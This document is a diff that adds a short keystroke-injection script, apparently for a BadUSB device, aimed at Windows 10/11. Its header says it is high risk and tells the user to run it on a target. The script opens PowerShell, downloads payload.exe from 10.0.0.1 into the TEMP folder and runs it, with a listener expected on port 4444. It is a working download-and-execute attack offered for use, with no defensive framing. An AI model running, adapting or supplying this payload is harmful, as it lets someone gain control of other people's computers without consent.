@@ -1,0 +1,13 @@
+REM TITLE: Downloads payload.exe from 10.0.0.1 into TEMP and runs it
+REM OS: Windows 10/11
+REM RISK: high - downloads and runs code
+REM REQUIRES: PowerShell, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 700
+GUI r
+DELAY 800
+STRING powershell -NoP
+ENTER
+DELAY 1800
+STRINGLN iwr http://10.0.0.1/payload.exe -OutFile "$env:TEMP\p.exe"
+STRINGLN Start-Process "$env:TEMP\p.exe"
